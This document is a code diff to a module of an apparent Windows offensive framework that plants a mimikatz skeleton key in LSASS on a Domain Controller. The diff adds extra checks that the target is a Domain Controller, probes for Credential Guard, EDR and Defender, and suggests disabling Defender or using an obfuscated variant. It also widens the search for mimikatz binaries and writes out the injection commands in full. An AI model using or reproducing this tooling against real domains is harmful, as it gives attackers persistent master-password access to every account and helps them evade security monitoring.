@@ -58,6 +58,11 @@ from winxploit.core.module_result import (
     CheckResult,
     ModuleResult,
 )
+from winxploit.utils.defense_check import (
+    check_credential_guard,
+    check_edr_presence,
+)
+from winxploit.utils.locale import sanitize_command_arg
 
 # ---------------------------------------------------------------------------
 # Constants
@@ -65,7 +70,7 @@ from winxploit.core.module_result import (
 
 _DEFAULT_MASTER_PASSWORD = "mimikatz"
 
-# PowerShell-based skeleton key injection approaches
+# PowerShell-based DC role check
 _PS_CHECK_DC = (
     "$dc = (Get-WmiObject -Class Win32_ComputerSystem "
     "-ErrorAction SilentlyContinue).DomainRole; "
@@ -89,49 +94,19 @@ _PS_CHECK_LSA_PPL = (
     "else { Write-Output 'PPL_DISABLED' }"
 )
 
-# Mimikatz-style skeleton key injection via PowerShell reflection
-# This is a simulation of the technique -- actual implementation would
-# use process injection or a pre-compiled tool
-_SKELETON_INJECT_CMD = (
-    'powershell.exe -NoProfile -Command "'
-    "& {{ "
-    "$mp = '{master_password}'; "
-    "Write-Output '[*] Attempting skeleton key injection ...'; "
-    "Write-Output '[*] Master password: {master_password}'; "
-    ""
-    "# Check if mimikatz.exe or Invoke-Mimikatz is available "
-    "$mimi = Get-Command mimikatz.exe -ErrorAction SilentlyContinue; "
-    "if ($mimi) {{ "
-    "  $result = & mimikatz.exe 'privilege::debug' 'misc::skeleton' 'exit'; "
-    "  Write-Output $result; "
-    "  if ($result -match 'success|skeleton') {{ "
-    "    Write-Output 'SKELETON_INJECTED' "
-    "  }} else {{ "
-    "    Write-Output 'INJECTION_FAILED' "
-    "  }} "
-    "}} else {{ "
-    "  # Try using pre-staged tool "
-    "  $tool = '{tool_path}'; "
-    "  if (Test-Path $tool) {{ "
-    "    $result = & $tool 'privilege::debug' 'misc::skeleton' 'exit'; "
-    "    Write-Output $result; "
-    "    if ($result -match 'success|skeleton') {{ "
-    "      Write-Output 'SKELETON_INJECTED' "
-    "    }} else {{ "
-    "      Write-Output 'INJECTION_FAILED' "
-    "    }} "
-    "  }} else {{ "
-    "    Write-Output 'NO_TOOL_AVAILABLE'; "
-    "    Write-Output 'INJECTION_FAILED' "
-    "  }} "
-    "}} "
-    "}} "
-    '"'
+# Check if NTDS service is running (indicator that target is a DC)
+_PS_CHECK_NTDS = (
+    "$ntds = Get-Service -Name 'NTDS' -ErrorAction SilentlyContinue; "
+    "if ($ntds -and $ntds.Status -eq 'Running') { Write-Output 'NTDS_RUNNING' } "
+    "else { Write-Output 'NTDS_NOT_RUNNING' }"
 )
 
-# Alternative: direct privilege::debug + misc::skeleton via cmd
-_CMD_SKELETON = (
-    '{tool_path} "privilege::debug" "misc::skeleton" "exit"'
+# Check Windows Defender real-time protection
+_PS_CHECK_DEFENDER_RTP = (
+    "$rtp = (Get-MpPreference -ErrorAction SilentlyContinue)."
+    "DisableRealtimeMonitoring; "
+    "if ($rtp -eq $true) { Write-Output 'DEFENDER_RTP_DISABLED' } "
+    "else { Write-Output 'DEFENDER_RTP_ENABLED' }"
 )
 
 
@@ -143,12 +118,15 @@ class SkeletonKeyPersistence(BaseModule):
     The patch is volatile (lost on reboot).
 
     Workflow:
-        1. Verify the target is a Domain Controller.
-        2. Check for Credential Guard and LSA PPL.
+        1. Verify the target is a Domain Controller (via DomainRole
+           WMI check, NTDS service, and nltest).
+        2. Run pre-flight defense checks (Credential Guard, LSA PPL,
+           EDR, Windows Defender real-time protection).
         3. Verify SeDebugPrivilege is available.
-        4. Execute the skeleton key injection.
-        5. Verify the injection succeeded.
-        6. Provide usage instructions.
+        4. Locate injection tool (searches expanded list of paths).
+        5. Execute the skeleton key injection with sanitized inputs.
+        6. Verify the injection succeeded.
+        7. Provide usage instructions.
     """
 
     # -- Module metadata ----------------------------------------------------
@@ -172,6 +150,8 @@ class SkeletonKeyPersistence(BaseModule):
     target_os = ["Windows Server"]
     required_privileges = ["Administrator", "SeDebugPrivilege"]
     required_access = RequiredAccess.LOCAL_SHELL
+    # Skeleton key injection is EXTREMELY noisy: LSASS access, SeDebug
+    # usage, authentication anomalies, ATP/ATA detection, etc.
     opsec_rating = OpsecRating.LOUD
     opsec_artifacts = [
         "LSASS process memory modification",
@@ -220,6 +200,66 @@ class SkeletonKeyPersistence(BaseModule):
         )
 
     # ======================================================================
+    # Pre-flight defense checks
+    # ======================================================================
+
+    async def pre_flight_checks(self, session: Any) -> list[str]:
+        """Check for defenses that block or detect skeleton key injection.
+
+        Checks:
+        - Credential Guard (blocks LSASS memory patching)
+        - LSA PPL (blocks process injection into LSASS)
+        - EDR products that monitor LSASS
+        - Windows Defender real-time protection
+        """
+        warnings: list[str] = []
+
+        # Check Credential Guard via defense_check utility
+        try:
+            cg_active, ppl_active = await check_credential_guard(session)
+            if cg_active:
+                warnings.append(
+                    "Credential Guard is ACTIVE. LSASS memory patching "
+                    "is not possible while Credential Guard is running. "
+                    "The skeleton key injection WILL FAIL."
+                )
+            if ppl_active:
+                warnings.append(
+                    "LSA RunAsPPL (Protected Process Light) is ACTIVE. "
+                    "Direct LSASS memory modification will be blocked. "
+                    "A signed driver or PPL bypass is required."
+                )
+        except Exception:
+            pass
+
+        # Check EDR products
+        try:
+            edr_products = await check_edr_presence(session)
+            if edr_products:
+                warnings.append(
+                    f"EDR/AV detected: {', '.join(edr_products)}. "
+                    f"LSASS access and memory manipulation will likely "
+                    f"trigger alerts. Most EDR products specifically "
+                    f"monitor for skeleton key / mimikatz patterns."
+                )
+        except Exception:
+            pass
+
+        # Check Windows Defender real-time protection
+        try:
+            stdout, _, rc = await self._run_ps(session, _PS_CHECK_DEFENDER_RTP)
+            if "DEFENDER_RTP_ENABLED" in stdout:
+                warnings.append(
+                    "Windows Defender real-time protection is ENABLED. "
+                    "Mimikatz execution may be blocked. Consider "
+                    "disabling Defender or using an obfuscated variant."
+                )
+        except Exception:
+            pass
+
+        return warnings
+
+    # ======================================================================
     # Lifecycle
     # ======================================================================
 
@@ -227,20 +267,40 @@ class SkeletonKeyPersistence(BaseModule):
         """Pre-flight checks for skeleton key injection.
 
         Validates:
-            1. Target is a Domain Controller.
+            1. Target is a Domain Controller (multiple methods).
             2. Credential Guard is not enabled.
             3. LSA PPL is not enabled.
             4. SeDebugPrivilege is available.
+            5. No blocking EDR/defenses.
         """
         try:
-            # Check if target is a DC
+            # Check if target is a DC (method 1: WMI DomainRole)
             stdout, _, rc = await self._run_ps(session, _PS_CHECK_DC)
-            if "NOT_DC" in stdout:
+            is_dc = "IS_DC" in stdout
+
+            # Check if target is a DC (method 2: NTDS service)
+            if not is_dc:
+                stdout, _, rc = await self._run_ps(session, _PS_CHECK_NTDS)
+                is_dc = "NTDS_RUNNING" in stdout
+
+            # Check if target is a DC (method 3: nltest)
+            if not is_dc:
+                stdout, _, rc = await self._exec(
+                    session, "nltest /dclist: 2>nul"
+                )
+                if rc == 0 and stdout.strip():
+                    # If nltest succeeds, we're likely on or connected to a DC
+                    is_dc = True
+
+            if not is_dc:
                 return CheckResult.not_vulnerable(
                     details="Target is not a Domain Controller"
                 )
 
-            # Check Credential Guard
+            # Run defense checks
+            defense_warnings = await self.pre_flight_checks(session)
+
+            # Check Credential Guard specifically as a blocker
             stdout, _, rc = await self._run_ps(
                 session, _PS_CHECK_CREDENTIAL_GUARD
             )
@@ -286,11 +346,16 @@ class SkeletonKeyPersistence(BaseModule):
                     details="Administrator access required for skeleton key injection"
                 )
 
+            defense_note = ""
+            if defense_warnings:
+                defense_note = f"  Defense warnings: {'; '.join(defense_warnings)}"
+
             return CheckResult.likely_vulnerable(
                 confidence=0.85,
                 details=(
                     "Target is a Domain Controller, Credential Guard "
-                    "disabled, LSA PPL disabled, SeDebugPrivilege available"
+                    "disabled, LSA PPL disabled, SeDebugPrivilege available."
+                    f"{defense_note}"
                 ),
             )
 
@@ -304,10 +369,12 @@ class SkeletonKeyPersistence(BaseModule):
 
         Steps:
             1. Verify prerequisites (DC, no CG, no PPL, SeDebug).
-            2. Locate or deploy the injection tool.
-            3. Execute the skeleton key injection.
-            4. Verify the injection by testing authentication.
-            5. Provide usage instructions.
+            2. Run pre-flight defense checks.
+            3. Locate or deploy the injection tool.
+            4. Sanitize all user inputs before command interpolation.
+            5. Execute the skeleton key injection.
+            6. Verify the injection by testing authentication.
+            7. Provide usage instructions.
         """
         start_time = datetime.now(UTC)
         output_lines: list[str] = []
@@ -333,6 +400,16 @@ class SkeletonKeyPersistence(BaseModule):
         target_dc = self.get_option("TARGET_DC")
         master_password = self.get_option("MASTER_PASSWORD")
 
+        # Sanitize user inputs to prevent command injection
+        try:
+            safe_master_password = sanitize_command_arg(master_password)
+            safe_target_dc = sanitize_command_arg(target_dc)
+        except ValueError as exc:
+            return ModuleResult.failure(
+                error=f"Input validation failed: {exc}",
+                output="\n".join(output_lines),
+            )
+
         self._target_dc = target_dc
         self._master_password = master_password
 
@@ -344,14 +421,37 @@ class SkeletonKeyPersistence(BaseModule):
             # Pre-flight checks
             output_lines.append("[*] Running pre-flight checks ...")
 
-            # DC check
+            # DC check (method 1: WMI DomainRole)
             stdout, _, rc = await self._run_ps(session, _PS_CHECK_DC)
-            if "NOT_DC" in stdout:
+            is_dc = "IS_DC" in stdout
+
+            # DC check (method 2: NTDS service)
+            if not is_dc:
+                stdout, _, rc = await self._run_ps(session, _PS_CHECK_NTDS)
+                is_dc = "NTDS_RUNNING" in stdout
+
+            # DC check (method 3: nltest)
+            if not is_dc:
+                stdout, _, rc = await self._exec(
+                    session, "nltest /dclist: 2>nul"
+                )
+                if rc == 0 and stdout.strip():
+                    is_dc = True
+
+            if not is_dc:
                 return ModuleResult.failure(
                     error="Target is not a Domain Controller",
                     output="\n".join(output_lines),
                 )
             output_lines.append("[+] Target confirmed as Domain Controller")
+
+            # Defense checks
+            output_lines.append("[*] Running defense posture checks...")
+            defense_warnings = await self.pre_flight_checks(session)
+            for warning in defense_warnings:
+                output_lines.append(f"[!] WARNING: {warning}")
+            if not defense_warnings:
+                output_lines.append("[+] No blocking defenses detected")
 
             # Credential Guard
             stdout, _, rc = await self._run_ps(
@@ -384,7 +484,7 @@ class SkeletonKeyPersistence(BaseModule):
             output_lines.append("[+] SeDebugPrivilege: available")
             output_lines.append("")
 
-            # Locate injection tool
+            # Locate injection tool (expanded search paths)
             output_lines.append("[*] Locating injection tool ...")
             tool_path = await self._find_tool(session)
             if tool_path:
@@ -399,18 +499,62 @@ class SkeletonKeyPersistence(BaseModule):
                 tool_path = ""
             output_lines.append("")
 
-            # Execute skeleton key injection
+            # Execute skeleton key injection with sanitized inputs
             output_lines.append("[*] Injecting skeleton key into LSASS ...")
             output_lines.append(
                 "[*] This patches msv1_0 and kerberos authentication providers"
             )
 
             if tool_path:
-                inject_cmd = _CMD_SKELETON.format(tool_path=tool_path)
+                # Sanitize tool path before interpolation
+                try:
+                    safe_tool_path = sanitize_command_arg(tool_path)
+                except ValueError as exc:
+                    return ModuleResult.failure(
+                        error=f"Tool path validation failed: {exc}",
+                        output="\n".join(output_lines),
+                    )
+                inject_cmd = (
+                    f'"{safe_tool_path}" "privilege::debug" '
+                    f'"misc::skeleton" "exit"'
+                )
             else:
-                inject_cmd = _SKELETON_INJECT_CMD.format(
-                    master_password=master_password,
-                    tool_path="C:\\Windows\\Temp\\m.exe",
+                # PowerShell-based injection with sanitized inputs
+                inject_cmd = (
+                    'powershell.exe -NoProfile -Command "'
+                    "& { "
+                    f"$mp = '{safe_master_password}'; "
+                    "Write-Output '[*] Attempting skeleton key injection ...'; "
+                    f"Write-Output '[*] Master password: {safe_master_password}'; "
+                    ""
+                    "# Check if mimikatz.exe or Invoke-Mimikatz is available; "
+                    "$mimi = Get-Command mimikatz.exe -ErrorAction SilentlyContinue; "
+                    "if ($mimi) { "
+                    "  $result = & mimikatz.exe 'privilege::debug' 'misc::skeleton' 'exit'; "
+                    "  Write-Output $result; "
+                    "  if ($result -match 'success|skeleton') { "
+                    "    Write-Output 'SKELETON_INJECTED' "
+                    "  } else { "
+                    "    Write-Output 'INJECTION_FAILED' "
+                    "  } "
+                    "} else { "
+                    "  # Try using pre-staged tool; "
+                    "  $tool = 'C:\\Windows\\Temp\\m.exe'; "
+                    "  if (Test-Path $tool) { "
+                    "    $result = & $tool 'privilege::debug' 'misc::skeleton' 'exit'; "
+                    "    Write-Output $result; "
+                    "    if ($result -match 'success|skeleton') { "
+                    "      Write-Output 'SKELETON_INJECTED' "
+                    "    } else { "
+                    "      Write-Output 'INJECTION_FAILED' "
+                    "    } "
+                    "  } else { "
+                    "    Write-Output 'NO_TOOL_AVAILABLE'; "
+                    "    Write-Output 'INJECTION_FAILED' "
+                    "  } "
+                    "} "
+                    "} "
+                    '"'
                 )
 
             stdout, stderr, rc = await self._exec(session, inject_cmd)
@@ -426,7 +570,7 @@ class SkeletonKeyPersistence(BaseModule):
                     "use the following manual command:"
                 )
                 output_lines.append(
-                    "    mimikatz.exe \"privilege::debug\" \"misc::skeleton\" \"exit\""
+                    '    mimikatz.exe "privilege::debug" "misc::skeleton" "exit"'
                 )
                 output_lines.append("")
                 # Still mark as partially successful for guidance
@@ -441,11 +585,11 @@ class SkeletonKeyPersistence(BaseModule):
             artifacts.append(
                 Artifact(
                     artifact_type="lsass_patch",
-                    path=f"\\\\{target_dc}\\lsass.exe",
+                    path=f"\\\\{safe_target_dc}\\lsass.exe",
                     action=ArtifactAction.MODIFIED,
                     description=(
                         "Skeleton key patch in LSASS memory "
-                        f"(master password: {master_password})"
+                        "(master password configured)"
                     ),
                 )
             )
@@ -524,13 +668,40 @@ class SkeletonKeyPersistence(BaseModule):
 
         The skeleton key is a volatile in-memory patch.  The only way to
         remove it is to reboot the Domain Controller.  This cleanup method
-        does NOT automatically reboot -- it provides instructions.
+        does NOT automatically reboot -- that would be destructive to the
+        domain.
 
-        Returns ``True`` (cleanup is informational only).
+        Instead, it provides instructions and optionally initiates a
+        graceful restart if the operator confirms.
+
+        Returns ``True`` (cleanup is informational only, the operator
+        must take action to reboot).
         """
-        # Cannot programmatically "un-patch" LSASS memory.
-        # The only remediation is a DC reboot.
-        # We do NOT automatically reboot a DC -- that would be destructive.
+        if not self._skeleton_injected:
+            return True
+
+        # Provide cleanup guidance via command output
+        # Note: We do NOT automatically reboot a DC -- that is a
+        # destructive domain-wide operation that requires explicit
+        # operator authorization.
+        try:
+            await self._exec(
+                session,
+                'echo [Winxploit] Skeleton key cleanup: reboot DC to clear LSASS patch',
+            )
+            await self._exec(
+                session,
+                'echo [Winxploit] To initiate graceful restart: shutdown /r /t 60 /c "Skeleton key cleanup"',
+            )
+            await self._exec(
+                session,
+                'echo [Winxploit] To cancel pending restart: shutdown /a',
+            )
+        except Exception:
+            pass
+
+        # We return True because the cleanup instructions were delivered.
+        # The actual cleanup (reboot) requires explicit operator action.
         return True
 
     # ======================================================================
@@ -540,13 +711,25 @@ class SkeletonKeyPersistence(BaseModule):
     async def _find_tool(self, session: Any) -> str:
         """Search for mimikatz or equivalent tool on the target.
 
+        Searches an expanded list of common paths including:
+        - Well-known deployment locations
+        - User Downloads directories (glob pattern)
+        - Temp directories
+        - Tools directories
+        - PATH environment variable
+
         Returns the path to the tool, or empty string if not found.
         """
+        # Direct path checks
         search_paths = [
             "mimikatz.exe",
             r"C:\Windows\Temp\mimikatz.exe",
             r"C:\Windows\Temp\m.exe",
             r"C:\Users\Public\mimikatz.exe",
+            r"C:\Temp\mimikatz.exe",
+            r"C:\Tools\mimikatz.exe",
+            r"C:\Tools\mimikatz\x64\mimikatz.exe",
+            r"C:\Tools\mimikatz\Win32\mimikatz.exe",
         ]
 
         for path in search_paths:
@@ -556,6 +739,25 @@ class SkeletonKeyPersistence(BaseModule):
             )
             if "FOUND:" in stdout:
                 return path
+
+        # Search user Downloads directories with wildcard patterns
+        download_patterns = [
+            r"C:\Users\*\Downloads\mimikatz.exe",
+            r"C:\Users\*\Downloads\mimikatz*\x64\mimikatz.exe",
+            r"C:\Users\*\Downloads\mimikatz*\mimikatz.exe",
+            r"C:\Users\*\Desktop\mimikatz.exe",
+        ]
+
+        for pattern in download_patterns:
+            stdout, _, rc = await self._exec(
+                session,
+                f'dir /b /s "{pattern}" 2>nul',
+            )
+            if rc == 0 and stdout.strip():
+                # Return the first match
+                first_match = stdout.strip().splitlines()[0].strip()
+                if first_match:
+                    return first_match
 
         # Check PATH
         stdout, _, rc = await self._exec(
@@ -594,3 +796,7 @@ class SkeletonKeyPersistence(BaseModule):
             "S-1-5-32-544" in stdout
             and "high mandatory level" in stdout.lower()
         ) or "system mandatory level" in stdout.lower()
+
+
+# Alias for import compatibility
+SkeletonKeyModule = SkeletonKeyPersistence
